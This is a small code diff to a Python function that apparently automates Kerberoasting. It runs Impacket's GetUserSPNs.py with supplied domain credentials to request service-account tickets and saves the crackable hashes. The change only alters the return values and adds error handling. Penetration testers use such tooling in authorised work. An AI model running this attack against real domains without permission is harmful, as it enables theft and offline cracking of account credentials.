@@ -355,7 +355,7 @@ def kerberoasting(r: str, f: str, d: str, u: str, p: str, k: bool) -> bool:
     base_cmd = ["GetUserSPNs.py", f"{d}/{u}:{p}", "-request", "-dc-host", dc_host_name] + kerberos_auth
 
     # Run the command and capture ALL output (stdout + stderr)
-    output, _ = run_command(base_cmd, "Request TGS for service accounts", capture_output=True, timeout=60)
+    output, return_code = run_command(base_cmd, "Request TGS for service accounts", capture_output=True, timeout=60)
 
     NTLM_FAILED = "NTLM negotiation failed"
     INVALID_CREDENTIALS = "invalidCredentials"
@@ -364,9 +364,12 @@ def kerberoasting(r: str, f: str, d: str, u: str, p: str, k: bool) -> bool:
         if not k:
             print_status("\n[!] KERBEROS RERUN DETECTED: NTLM negotiation failed.")
             print_status("      Switching entire script to Kerberos authentication for second pass.")
-            return True
+            return "rerun"
+
+    if return_code != 0:
+        return "failed"
 
     if output:
         save_kerberoast_hashes(output)
 
-    return False
+    return "ok"
